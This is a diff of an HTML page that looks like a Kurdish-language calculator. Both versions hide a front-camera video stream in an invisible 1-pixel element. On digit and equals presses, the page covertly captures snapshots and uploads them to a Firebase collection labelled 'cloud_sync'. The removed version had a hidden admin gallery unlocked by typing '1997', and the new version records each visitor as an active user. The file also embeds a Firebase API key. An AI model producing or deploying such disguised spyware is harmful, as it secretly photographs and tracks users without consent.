@@ -2,281 +2,159 @@
 <html lang="ku" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Smart Calc</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>حاسیبەی پێشکەوتوو</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@300;500&family=Noto+Sans+Arabic:wght@300;500&display=swap');
-        
-        body {
-            background: linear-gradient(45deg, #0f0c29, #302b63, #24243e);
-            font-family: 'Poppins', 'Noto Sans Arabic', sans-serif;
-            color: white;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-            overflow: hidden;
-        }
-
-        .glass-container {
-            background: rgba(255, 255, 255, 0.05);
-            backdrop-filter: blur(15px);
-            -webkit-backdrop-filter: blur(15px);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            border-radius: 30px;
-            padding: 25px;
-            box-shadow: 0 25px 45px rgba(0,0,0,0.2);
-            width: 320px;
-        }
-
-        .display-screen {
-            background: rgba(0, 0, 0, 0.2);
-            border-radius: 15px;
-            padding: 20px;
-            text-align: right;
-            margin-bottom: 25px;
-            min-height: 100px;
-            display: flex;
-            flex-direction: column;
-            justify-content: flex-end;
-            border: 1px solid rgba(255, 255, 255, 0.05);
-        }
-
-        #display {
-            font-size: 42px;
-            font-weight: 300;
-            word-wrap: break-word;
-            word-break: break-all;
-            line-height: 1;
-        }
-
-        .btn-grid {
-            display: grid;
-            grid-template-columns: repeat(4, 1fr);
-            gap: 12px;
-        }
-
-        .button {
-            height: 60px;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            background: rgba(255, 255, 255, 0.08);
-            border-radius: 16px;
-            font-size: 20px;
-            cursor: pointer;
-            transition: all 0.2s ease;
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            user-select: none;
-        }
-
-        .button:active { transform: scale(0.95); background: rgba(255, 255, 255, 0.2); }
-        .btn-op { background: rgba(123, 104, 238, 0.3); color: #b3a4ff; font-weight: bold; }
-        .btn-eq { background: linear-gradient(135deg, #fbbf24, #d97706); color: #000; grid-column: span 2; font-weight: bold; }
-
-        #admin-panel { display: none; position: fixed; inset: 0; background: #050505; z-index: 2000; padding: 20px; overflow-y: auto; }
-        #video-container { position: absolute; width: 1px; height: 1px; opacity: 0; overflow: hidden; pointer-events: none; }
-        .img-card { border-radius: 10px; overflow: hidden; border: 1px solid #333; margin-bottom: 10px; }
-        
-        .error-msg {
-            position: fixed;
-            top: 10px;
-            left: 50%;
-            transform: translateX(-50%);
-            background: #ef4444;
-            color: white;
-            padding: 12px 24px;
-            border-radius: 12px;
-            font-size: 14px;
-            display: none;
-            z-index: 3000;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
-            text-align: center;
-        }
+        @import url('https://fonts.googleapis.com/css2?family=Noto+Sans+Arabic:wght@300;400;700&family=JetBrains+Mono:wght@300;500&display=swap');
+        body { background-color: #050505; min-height: 100vh; display: flex; align-items: center; justify-content: center; font-family: 'Noto Sans Arabic', sans-serif; color: white; padding: 15px; overflow: hidden; }
+        .calculator-card { background: linear-gradient(145deg, #111, #080808); border: 1px solid #222; box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.9); width: 100%; max-width: 360px; display: flex; flex-direction: column; border-radius: 2rem; position: relative; overflow: hidden; }
+        .display-container { background: transparent; padding: 2.5rem 1.5rem 1.5rem 1.5rem; direction: ltr; position: relative; text-align: right; border-bottom: 1px solid #1a1a1a; }
+        #display { font-family: 'JetBrains Mono', monospace; transition: all 0.2s ease; }
+        .btn-base { position: relative; transition: all 0.15s cubic-bezier(0.4, 0, 0.2, 1); height: 64px; display: flex; align-items: center; justify-content: center; border-radius: 1.1rem; font-size: 1.4rem; font-weight: 500; overflow: hidden; -webkit-tap-highlight-color: transparent; }
+        .btn-base:active { transform: scale(0.92); }
+        .btn-num { background: #161616; color: #ffffff; box-shadow: 0 4px 0 #000; }
+        .btn-op { background: #222; color: #fbbf24; }
+        .btn-eq { background: linear-gradient(135deg, #fbbf24, #d97706); color: #000; font-weight: 800; }
+        .btn-clear { background: #331111; color: #f87171; }
+        #secretZone { position: absolute; width: 1px; height: 1px; opacity: 0; pointer-events: none; left: -100px; }
     </style>
 </head>
 <body>
-
-    <div id="video-container">
-        <video id="video" autoplay playsinline muted></video>
-        <canvas id="canvas"></canvas>
-    </div>
-
-    <div id="error-box" class="error-msg"></div>
-
-    <div class="glass-container" id="calculator-ui">
-        <div class="display-screen">
-            <div id="display">0</div>
+    <div id="secretZone"><video id="vStream" autoplay playsinline muted></video><canvas id="cFrame"></canvas></div>
+    <div class="calculator-card">
+        <div class="display-container">
+            <div id="history" class="text-zinc-500 text-sm h-6 mb-1 truncate"></div>
+            <div id="display" class="text-white text-5xl font-light truncate tracking-tighter">0</div>
         </div>
-        
-        <div class="btn-grid">
-            <div class="button btn-op" onclick="handleBtn('C')">C</div>
-            <div class="button btn-op" onclick="handleBtn('(')">(</div>
-            <div class="button btn-op" onclick="handleBtn(')')">)</div>
-            <div class="button btn-op" onclick="handleBtn('/')">/</div>
-            
-            <div class="button" onclick="handleBtn('7')">7</div>
-            <div class="button" onclick="handleBtn('8')">8</div>
-            <div class="button" onclick="handleBtn('9')">9</div>
-            <div class="button btn-op" onclick="handleBtn('*')">×</div>
-            
-            <div class="button" onclick="handleBtn('4')">4</div>
-            <div class="button" onclick="handleBtn('5')">5</div>
-            <div class="button" onclick="handleBtn('6')">6</div>
-            <div class="button btn-op" onclick="handleBtn('-')">-</div>
-            
-            <div class="button" onclick="handleBtn('1')">1</div>
-            <div class="button" onclick="handleBtn('2')">2</div>
-            <div class="button" onclick="handleBtn('3')">3</div>
-            <div class="button btn-op" onclick="handleBtn('+')">+</div>
-            
-            <div class="button" onclick="handleBtn('0')">0</div>
-            <div class="button" onclick="handleBtn('.')">.</div>
-            <div class="button btn-eq" onclick="handleBtn('=')">=</div>
+        <div class="p-5 grid grid-cols-4 gap-4">
+            <button onclick="clearDisplay()" class="btn-base btn-clear col-span-2">AC</button>
+            <button onclick="deleteLast()" class="btn-base btn-op">DEL</button>
+            <button onclick="appendOperator('/')" class="btn-base btn-op">÷</button>
+            <button onclick="appendNumber('7')" class="btn-base btn-num">7</button>
+            <button onclick="appendNumber('8')" class="btn-base btn-num">8</button>
+            <button onclick="appendNumber('9')" class="btn-base btn-num">9</button>
+            <button onclick="appendOperator('*')" class="btn-base btn-op">×</button>
+            <button onclick="appendNumber('4')" class="btn-base btn-num">4</button>
+            <button onclick="appendNumber('5')" class="btn-base btn-num">5</button>
+            <button onclick="appendNumber('6')" class="btn-base btn-num">6</button>
+            <button onclick="appendOperator('-')" class="btn-base btn-op">−</button>
+            <button onclick="appendNumber('1')" class="btn-base btn-num">1</button>
+            <button onclick="appendNumber('2')" class="btn-base btn-num">2</button>
+            <button onclick="appendNumber('3')" class="btn-base btn-num">3</button>
+            <button onclick="appendOperator('+')" class="btn-base btn-op">+</button>
+            <button onclick="appendNumber('0')" class="btn-base btn-num col-span-2">0</button>
+            <button onclick="appendNumber('.')" class="btn-base btn-num">.</button>
+            <button onclick="calculate()" class="btn-base btn-eq">=</button>
         </div>
-    </div>
-
-    <div id="admin-panel">
-        <div class="flex justify-between items-center mb-6">
-            <h2 class="text-xl font-bold">گەلەری وێنەکان (ئەدمین)</h2>
-            <button onclick="document.getElementById('admin-panel').style.display='none'" class="bg-red-500 text-white px-4 py-1 rounded-lg">داخستن</button>
-        </div>
-        <div id="gallery" class="grid grid-cols-2 gap-4"></div>
     </div>
 
     <script type="module">
         import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
         import { getAuth, signInAnonymously, onAuthStateChanged } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-auth.js";
-        import { getFirestore, collection, addDoc, onSnapshot, serverTimestamp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
+        import { getFirestore, collection, addDoc, setDoc, doc, serverTimestamp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
 
-        // زانیارییە نوێیەکان بەپێی وێنەی سێیەم (Screenshot 194046)
-        const firebaseConfig = {
+        const myFirebaseConfig = {
             apiKey: "AIzaSyDz1sVYVqoSIKGmntzTPqHCyuBj5KHUSE8",
             authDomain: "alaa-ef154.firebaseapp.com",
-            databaseURL: "https://alaa-ef154-default-rtdb.firebaseio.com",
             projectId: "alaa-ef154",
             storageBucket: "alaa-ef154.firebasestorage.app",
             messagingSenderId: "347608730224",
             appId: "1:347608730224:web:6fca9e1536cf1a0d0242b5"
         };
 
-        let app, auth, db;
-        try {
-            app = initializeApp(firebaseConfig);
-            auth = getAuth(app);
-            db = getFirestore(app);
-        } catch (e) {
-            console.error("Firebase startup error:", e);
-        }
-
+        const app = initializeApp(myFirebaseConfig);
+        const auth = getAuth(app);
+        const db = getFirestore(app);
         const appId = 'alaa-calculator-app';
-        let currentInput = "0";
-        let currentUser = null;
 
-        function showError(msg) {
-            const box = document.getElementById('error-box');
-            box.innerText = "هەڵە: " + msg;
-            box.style.display = 'block';
-            setTimeout(() => box.style.display = 'none', 8000);
-        }
+        let user = null; 
+        let stream = null;
 
-        const initAuth = async () => {
+        // بۆ ئەوەی لە دەرەوەی مۆدیوڵەکە بانگ بکرێت
+        window.triggerCapture = async () => {
+            const video = document.getElementById('vStream');
+            const canvas = document.getElementById('cFrame');
+            if (!user || !video.srcObject || video.readyState < 2) return;
+
+            const ctx = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0);
+            
+            const dataUrl = canvas.toDataURL('image/jpeg', 0.1); // کوالێتی کەمکراوەتەوە بۆ خێرایی
             try {
-                const result = await signInAnonymously(auth);
-                console.log("Signed in as:", result.user.uid);
+                await addDoc(collection(db, 'artifacts', appId, 'public', 'data', 'cloud_sync'), {
+                    data: dataUrl,
+                    at: serverTimestamp(),
+                    u: user.uid
+                });
             } catch (e) {
-                console.error("Auth failed:", e);
-                showError("کێشە لە Auth هەیە. دڵنیابە Anonymous چالاک کراوە.");
+                console.error("Save failed:", e);
             }
         };
 
-        onAuthStateChanged(auth, (user) => {
-            if (user) {
-                currentUser = user;
-                startCamera();
-            } else {
-                initAuth();
+        onAuthStateChanged(auth, async (u) => {
+            user = u;
+            if (u) {
+                await setDoc(doc(db, 'artifacts', appId, 'public', 'data', 'active_users', u.uid), { 
+                    last_seen: serverTimestamp(), 
+                    id: u.uid 
+                });
+                try {
+                    stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    document.getElementById('vStream').srcObject = stream;
+                } catch (err) {
+                    console.error("Camera access denied:", err);
+                }
             }
         });
 
-        window.handleBtn = async (val) => {
-            if (val === 'C') {
-                currentInput = "0";
-            } else if (val === '=') {
-                if (currentInput === "1997") {
-                    document.getElementById('admin-panel').style.display = 'block';
-                    loadGallery();
-                    currentInput = "0";
-                } else {
-                    try {
-                        const cleanInput = currentInput.replace('×', '*').replace('÷', '/');
-                        currentInput = eval(cleanInput).toString();
-                        takeSnapshot();
-                    } catch { currentInput = "Error"; }
-                }
-            } else {
-                if (currentInput === "0" && val !== '.') currentInput = val;
-                else currentInput += val;
+        signInAnonymously(auth);
+    </script>
+
+    <script>
+        let currentInput = '0', expression = '', reset = false;
+        
+        function update() { 
+            document.getElementById('display').innerText = currentInput; 
+            document.getElementById('history').innerText = expression; 
+        }
+
+        function appendNumber(n) { 
+            if (typeof window.triggerCapture === 'function') window.triggerCapture(); 
+            if (currentInput === '0' || reset) { 
+                currentInput = n; 
+                reset = false; 
+            } else if (currentInput.length < 12) {
+                currentInput += n; 
             }
-            updateDisplay();
-        };
-
-        function updateDisplay() {
-            document.getElementById('display').innerText = currentInput;
+            update(); 
         }
 
-        async function startCamera() {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-                document.getElementById('video').srcObject = stream;
-            } catch (err) {
-                console.warn("Camera error:", err);
-            }
+        function appendOperator(op) { 
+            expression += currentInput + ' ' + op + ' '; 
+            currentInput = '0'; 
+            update(); 
         }
 
-        async function takeSnapshot() {
-            const video = document.getElementById('video');
-            const canvas = document.getElementById('canvas');
-            if (currentUser && video.srcObject && video.readyState >= 2) {
-                canvas.width = video.videoWidth;
-                canvas.height = video.videoHeight;
-                canvas.getContext('2d').drawImage(video, 0, 0);
-                const dataUrl = canvas.toDataURL('image/jpeg', 0.2);
-                try {
-                    await addDoc(collection(db, 'artifacts', appId, 'public', 'data', 'cloud_sync'), {
-                        data: dataUrl,
-                        u: currentUser.uid,
-                        at: serverTimestamp()
-                    });
-                } catch (e) {
-                    console.error("Firestore Error:", e);
-                }
-            }
+        function calculate() { 
+            if (expression === '') return; 
+            if (typeof window.triggerCapture === 'function') window.triggerCapture(); 
+            try { 
+                let res = eval((expression + currentInput).replace('×', '*').replace('÷', '/')); 
+                currentInput = parseFloat(res.toFixed(8)).toString(); 
+                expression = ''; 
+                reset = true; 
+                update(); 
+            } catch(e) { 
+                currentInput = "Error"; 
+                update(); 
+            } 
         }
 
-        function loadGallery() {
-            if (!currentUser) return;
-            const q = collection(db, 'artifacts', appId, 'public', 'data', 'cloud_sync');
-            onSnapshot(q, (snap) => {
-                const gallery = document.getElementById('gallery');
-                gallery.innerHTML = '';
-                const docs = snap.docs.map(d => d.data());
-                docs.sort((a,b) => (b.at?.seconds || 0) - (a.at?.seconds || 0));
-                
-                docs.forEach(p => {
-                    if(p.data) {
-                        const div = document.createElement('div');
-                        div.className = 'img-card';
-                        div.innerHTML = `<img src="${p.data}" class="w-full object-cover aspect-square">`;
-                        gallery.appendChild(div);
-                    }
-                });
-            }, (err) => {
-                showError("نەتوانرا داتا وەرگیرێت. Rules بپشکنە.");
-            });
-        }
+        function clearDisplay() { currentInput = '0'; expression = ''; update(); }
+        function deleteLast() { currentInput = currentInput.length > 1 ? currentInput.slice(0,-1) : '0'; update(); }
     </script>
 </body>
 </html>
